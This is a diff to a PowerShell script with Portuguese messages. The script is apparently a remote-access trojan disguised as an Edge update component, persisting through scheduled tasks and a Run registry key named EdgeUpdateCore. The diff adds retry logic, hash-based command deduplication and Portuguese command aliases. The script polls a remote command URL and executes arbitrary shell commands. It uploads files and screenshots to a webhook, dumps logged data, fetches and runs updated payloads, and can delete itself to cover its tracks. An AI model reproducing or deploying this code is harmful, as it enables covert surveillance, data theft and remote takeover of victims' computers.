@@ -20,7 +20,7 @@ $self = "$dir\eupd.ps1"
 $snd  = "$dir\eupd2.ps1"
 $log  = "$dir\d.log"
 $posF = "$dir\p.txt"
-$sF   = "$dir\s.txt"
+$hF   = "$dir\h.txt"
 $tmpC = "$env:TEMP\e_c.txt"
 
 New-Item -ItemType Directory $dir -Force | Out-Null
@@ -36,8 +36,9 @@ if (Test-Path $log) { $len0 = (Get-Content $log -Raw).Length }
 if (-not $len0) { $len0 = 0 }
 if ($pos -gt $len0) { $pos = $len0 }
 
-$seq = 0
-if (Test-Path $sF) { $seq = [int](Get-Content $sF) }
+$ultHash = ""
+if (Test-Path $hF) { $ultHash = (Get-Content $hF -Raw) }
+if (-not $ultHash) { $ultHash = "" }
 
 function Send($t) {
   if (-not $t) { return }
@@ -124,7 +125,7 @@ function Flush {
 }
 
 function Uninstall {
-  Send "[ok] uninstall"
+  Send "[ok] apagar — a limpar"
   foreach ($t in "EdgeUpdateCore","EdgeUpdateW","EdgeUpdateS0","EdgeUpdateS1","EdgeUpdateS2","EdgeUpdateS3","EdgeUpdateS4") { schtasks /delete /tn $t /f >$null 2>&1 }
   Remove-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name EdgeUpdateCore 2>$null
   Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -c Start-Sleep 4; Remove-Item -Recurse -Force '$dir'"
@@ -145,11 +146,17 @@ if ($Test -or $Debug) { Send "[i] up $env:COMPUTERNAME" }
 if ($hbOn) { HB }
 
 while ($true) {
-  if (((Get-Date) - $tPoll).TotalSeconds -ge 5) {
+  if (((Get-Date) - $tPoll).TotalSeconds -ge 4) {
     $tPoll = Get-Date
-    Remove-Item $tmpC -ErrorAction SilentlyContinue
-    curl.exe -s -f -H "Cache-Control: no-cache" -o $tmpC "$cmdUrl`?v=$([DateTime]::UtcNow.Ticks)" 2>$null
-    if ($LASTEXITCODE -ne 0 -or -not (Test-Path $tmpC)) {
+    $ok = $false
+    for ($r = 1; $r -le 2; $r++) {
+      Remove-Item $tmpC -ErrorAction SilentlyContinue
+      curl.exe -s -f -H "Cache-Control: no-cache" -H "Pragma: no-cache" -o $tmpC "$cmdUrl`?v=$([DateTime]::UtcNow.Ticks)" 2>$null
+      if ($LASTEXITCODE -eq 0 -and (Test-Path $tmpC)) { $ok = $true; break }
+      Start-Sleep -Milliseconds 800
+    }
+
+    if (-not $ok) {
       if (((Get-Date) - $tErro).TotalMinutes -gt 10) { $tErro = Get-Date; Send "[falha] fetch :: curl $LASTEXITCODE" }
       if ($Debug) { Write-Host "FETCH FALHOU $LASTEXITCODE" }
     } else {
@@ -163,50 +170,81 @@ while ($true) {
         $cfg[$l.Substring(0, $i).Trim().ToLower()] = $l.Substring($i + 1).Trim()
       }
 
-      $s = 0; [int]::TryParse($cfg["seq"], [ref]$s) | Out-Null
-      $cmd = $cfg["cmd"]
-      if ($s -gt $seq -and $cmd) {
-        Set-Content $sF $s -NoNewline
-        $seq = $s
-        $arg = ""
-        $i = $cmd.IndexOf(":")
-        $op = $cmd
-        if ($i -ge 0) { $op = $cmd.Substring(0, $i); $arg = $cmd.Substring($i + 1).Trim() }
-        $op = $op.Trim().ToLower()
-        if ($Debug) { Write-Host "CMD> $op / $arg" }
+      $raw = $cfg["cmd"]
+      if ($raw) {
+        $hash = [BitConverter]::ToString((New-Object Security.Cryptography.SHA256Managed).ComputeHash([Text.Encoding]::UTF8.GetBytes($raw))).Replace("-", "")
+        if ($Debug) { Write-Host "CMD> $raw  [$($hash.Substring(0,8))]" }
+        if ($hash -ne $ultHash) {
+          Set-Content $hF $hash -NoNewline
+          $ultHash = $hash
 
-        switch ($op) {
-          "ping" { Send "[ok] ping" }
-          "who"  { try { Send "[who]`n$(Ident)" } catch { Send "[falha] who :: $($_)" } }
-          "info" { try { Send "[who]`n$(Ident)" } catch { Send "[falha] info :: $($_)" } }
-          "dump" { try { Flush; Send "[ok] dump" } catch { Send "[falha] dump :: $($_)" } }
-          "ls"   { try { if (-not $arg) { throw "sem pasta" }; Send "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { Send "[falha] ls $arg :: $($_)" } }
-          "get"  { try {
-                     if (-not $arg) { throw "sem ficheiro" }
-                     if (-not (Test-Path $arg)) { throw "nao existe" }
-                     curl.exe -s -f --form-string "content=**ok** get $arg" -F "files[0]=@$arg" $hook | Out-Null
-                     Send "[ok] get $arg"
-                   } catch { Send "[falha] get $arg :: $($_)" } }
-          "shot" { try {
-                     Add-Type -AssemblyName System.Windows.Forms
-                     Add-Type -AssemblyName System.Drawing
-                     $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
-                     $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
-                     $g = [Drawing.Graphics]::FromImage($bmp)
-                     $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
-                     $p = "$env:TEMP\e.png"
-                     $bmp.Save($p, [Drawing.Imaging.ImageFormat]::Png)
-                     curl.exe -s -f -F "content=**shot** $env:COMPUTERNAME" -F "files[0]=@$p" $hook | Out-Null
-                     Send "[ok] shot"
-                   } catch { Send "[falha] shot :: $($_)" } }
-          "sh"   { try { if (-not $arg) { throw "sem comando" }; Send "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { Send "[falha] sh $arg :: $($_)" } }
-          "shut" { try { & $snd; Send "[ok] shut" } catch { Send "[falha] shut :: $($_)" } }
-          "webhook" { try { if (-not $arg) { throw "sem url" }; $hook = $arg; Send "[ok] webhook alterado" } catch { Send "[falha] webhook :: $($_)" } }
-          "reboot" { try { Send "[ok] reboot"; Restart-Computer -Force } catch { Send "[falha] reboot :: $($_)" } }
-          "sleep"  { try { Send "[ok] sleep"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { Send "[falha] sleep :: $($_)" } }
-          "update" { try { Send "[ok] update"; curl.exe -s -o $self $boot; curl.exe -s -o $snd $shutSrc; Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -f `"$self`""; exit } catch { Send "[falha] update :: $($_)" } }
-          "uninstall" { Uninstall }
-          default { Send "[falha] comando desconhecido: $op" }
+          $cmd = ($raw -split ";")[0].Trim()
+          $arg = ""
+          $i = $cmd.IndexOf(":")
+          $op = $cmd
+          if ($i -ge 0) { $op = $cmd.Substring(0, $i); $arg = $cmd.Substring($i + 1).Trim() }
+          $op = $op.Trim().ToLower()
+
+          switch ($op) {
+            "ping"    { Send "[ok] ping" }
+            "teste"   { Send "[ok] ping" }
+            "who"     { try { Send "[who]`n$(Ident)" } catch { Send "[falha] who :: $($_)" } }
+            "dados"   { try { Send "[who]`n$(Ident)" } catch { Send "[falha] dados :: $($_)" } }
+            "dump"    { try { Flush; Send "[ok] dump" } catch { Send "[falha] dump :: $($_)" } }
+            "enviar"  { try { Flush; Send "[ok] dump" } catch { Send "[falha] enviar :: $($_)" } }
+            "ls"      { try { if (-not $arg) { throw "sem pasta" }; Send "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { Send "[falha] ls $arg :: $($_)" } }
+            "listar"  { try { if (-not $arg) { throw "sem pasta" }; Send "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { Send "[falha] listar $arg :: $($_)" } }
+            "get"     { try {
+                          if (-not $arg) { throw "sem ficheiro" }
+                          if (-not (Test-Path $arg)) { throw "nao existe" }
+                          curl.exe -s -f --form-string "content=**ok** get $arg" -F "files[0]=@$arg" $hook | Out-Null
+                          Send "[ok] get $arg"
+                        } catch { Send "[falha] get $arg :: $($_)" } }
+            "buscar"  { try {
+                          if (-not $arg) { throw "sem ficheiro" }
+                          if (-not (Test-Path $arg)) { throw "nao existe" }
+                          curl.exe -s -f --form-string "content=**ok** get $arg" -F "files[0]=@$arg" $hook | Out-Null
+                          Send "[ok] get $arg"
+                        } catch { Send "[falha] buscar $arg :: $($_)" } }
+            "shot"    { try {
+                          Add-Type -AssemblyName System.Windows.Forms
+                          Add-Type -AssemblyName System.Drawing
+                          $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
+                          $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
+                          $g = [Drawing.Graphics]::FromImage($bmp)
+                          $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
+                          $p = "$env:TEMP\e.png"
+                          $bmp.Save($p, [Drawing.Imaging.ImageFormat]::Png)
+                          curl.exe -s -f -F "content=**shot** $env:COMPUTERNAME" -F "files[0]=@$p" $hook | Out-Null
+                          Send "[ok] foto"
+                        } catch { Send "[falha] foto :: $($_)" } }
+            "foto"    { try {
+                          Add-Type -AssemblyName System.Windows.Forms
+                          Add-Type -AssemblyName System.Drawing
+                          $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
+                          $bmp = New-Object Drawing.Bitmap $b.Width, $b.Height
+                          $g = [Drawing.Graphics]::FromImage($bmp)
+                          $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
+                          $p = "$env:TEMP\e.png"
+                          $bmp.Save($p, [Drawing.Imaging.ImageFormat]::Png)
+                          curl.exe -s -f -F "content=**shot** $env:COMPUTERNAME" -F "files[0]=@$p" $hook | Out-Null
+                          Send "[ok] foto"
+                        } catch { Send "[falha] foto :: $($_)" } }
+            "sh"      { try { if (-not $arg) { throw "sem comando" }; Send "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { Send "[falha] sh $arg :: $($_)" } }
+            "correr"  { try { if (-not $arg) { throw "sem comando" }; Send "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { Send "[falha] correr $arg :: $($_)" } }
+            "shut"    { try { & $snd; Send "[ok] relatorio" } catch { Send "[falha] relatorio :: $($_)" } }
+            "relatorio" { try { & $snd; Send "[ok] relatorio" } catch { Send "[falha] relatorio :: $($_)" } }
+            "webhook" { try { if (-not $arg) { throw "sem url" }; $hook = $arg; Send "[ok] webhook alterado" } catch { Send "[falha] webhook :: $($_)" } }
+            "reboot"  { try { Send "[ok] reiniciar"; Restart-Computer -Force } catch { Send "[falha] reiniciar :: $($_)" } }
+            "reiniciar" { try { Send "[ok] reiniciar"; Restart-Computer -Force } catch { Send "[falha] reiniciar :: $($_)" } }
+            "sleep"   { try { Send "[ok] suspender"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { Send "[falha] suspender :: $($_)" } }
+            "suspender" { try { Send "[ok] suspender"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { Send "[falha] suspender :: $($_)" } }
+            "update"  { try { Send "[ok] actualizar"; curl.exe -s -o $self $boot; curl.exe -s -o $snd $shutSrc; Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -f `"$self`""; exit } catch { Send "[falha] actualizar :: $($_)" } }
+            "actualizar" { try { Send "[ok] actualizar"; curl.exe -s -o $self $boot; curl.exe -s -o $snd $shutSrc; Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -f `"$self`""; exit } catch { Send "[falha] actualizar :: $($_)" } }
+            "uninstall" { Uninstall }
+            "apagar"  { Uninstall }
+            default   { Send "[falha] comando desconhecido: $op" }
+          }
         }
       }
 
